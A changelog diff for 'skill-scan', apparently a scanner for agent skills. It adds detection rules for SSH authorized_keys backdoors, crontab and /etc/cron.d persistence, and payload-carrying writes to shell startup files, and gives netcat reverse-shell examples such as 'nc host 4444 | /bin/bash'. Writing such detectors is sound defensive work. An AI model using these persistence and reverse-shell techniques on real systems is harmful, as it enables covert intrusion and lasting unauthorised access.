@@ -11,6 +11,19 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 ### Changed
 
+- **`skill-scan` catches persistence and backdoor installs.** New HIGH rules flag a skill
+  planting a foothold that outlives the task: a redirect, `tee` or `cp`/`mv`/`install` onto an
+  `authorized_keys` (SSH key backdoor), a `crontab -` / `crontab -u <user> -` stdin install or a
+  `crontab <file>` install, and a write/`cp`/`mv`/`install`/`ln` into a system auto-run location
+  (`/etc/cron.d`, `/etc/cron.{daily,hourly,weekly,monthly}`, `/var/spool/cron`, `/etc/crontab`,
+  `/etc/rc.local`, `/etc/profile.d`). A write into a shell startup file (`.bashrc`,
+  `.bash_profile`, `.bash_login`, `.zshrc`, `.zprofile`, `.zshenv`, `.zlogin`, `.profile`,
+  `/etc/profile`, `/etc/bash.bashrc`) is HIGH only when the same command carries a payload
+  (`curl`, `wget`, `nc`, `socat`, `base64`, `/dev/tcp`); the everyday
+  `echo 'export PATH=...' >> ~/.bashrc` install step is a MEDIUM. Reads (`crontab -l`,
+  `source ~/.bashrc`), markdown blockquotes, HTML links to rc files and a foundry
+  `[profile.default]` block stay clean. First-party skills are unchanged (93 files scanned by
+  `--all`, 0 FAIL). (#1427)
 - **`skill-scan` catches netcat reverse shells that carry no exec flag.** Two new HIGH rules
   flag the netcat reverse shells the `-e`/`-c` command-execution rule missed: a socket piped
   into a bare interpreter (`nc host port | sh`, `nc host 4444 | /bin/bash`, `… | bash -i`) and
